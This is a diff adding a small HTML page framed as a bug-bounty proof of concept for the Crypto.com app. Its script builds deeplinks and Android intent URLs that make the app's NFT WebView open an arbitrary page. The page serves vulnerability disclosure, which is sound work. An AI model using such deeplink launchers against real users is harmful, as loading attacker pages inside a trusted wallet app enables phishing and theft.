@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>NFT drop</title>
+<style>
+  body { font-family: system-ui, sans-serif; margin: 24px; background: #0b1426; color: #e8edf5; }
+  a.btn { display: block; margin: 16px 0; padding: 14px; border-radius: 10px; background: #1199fa; color: #fff; text-align: center; text-decoration: none; font-weight: 600; }
+  code { word-break: break-all; font-size: 12px; color: #94a3b8; }
+</style>
+</head>
+<body>
+  <h2>Security research PoC (Crypto.com HackerOne)</h2>
+  <p>Opens the Crypto.com App's NFT WebView on the researcher's own PoC page through the
+     <code>monaco://crm/nft?url=</code> deeplink. Test only on your own device and account.</p>
+
+  <!-- Variant 1: custom scheme link -->
+  <a class="btn" id="l1" href="#">Open in Crypto.com App (monaco://)</a>
+  <!-- Variant 2: Chrome intent:// URL, pinned to the official package -->
+  <a class="btn" id="l2" href="#">Open in Crypto.com App (intent://)</a>
+
+  <p>Target URL:</p>
+  <code id="t"></code>
+
+<script>
+  // The PoC page is assumed to sit next to this file (same folder on GitHub Pages).
+  var target = new URL('poc.html', location.href).href;
+  var enc = encodeURIComponent(target);
+  document.getElementById('t').textContent = target;
+  document.getElementById('l1').href = 'monaco://crm/nft?url=' + enc;
+  document.getElementById('l2').href = 'intent://crm/nft?url=' + enc + '#Intent;scheme=monaco;package=co.mona.android;end';
+</script>
+</body>
+</html>
